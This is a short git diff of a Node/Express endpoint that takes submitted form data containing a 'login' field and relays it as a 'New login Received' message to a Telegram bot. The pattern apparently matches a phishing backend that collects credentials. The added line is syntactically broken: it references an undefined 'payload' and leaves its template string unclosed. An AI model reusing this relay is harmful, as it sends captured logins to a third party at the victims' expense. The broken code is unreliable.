@@ -18,7 +18,7 @@ app.post('/api/formData', async (req, res) => {
       return res.status(400).json({ ok: false, error: 'Missing "login" field' });
     }
 
-    const text = `🛒 Newl login Received\n\nformData: ${formData}`;
+    const text = `🛒 Newl login Received\n\nformData: ${payload};
 
     const telegramUrl = `https://api.telegram.org/bot${process.env.TELEGRAM_BOT_TOKEN}/sendMessage`;
 
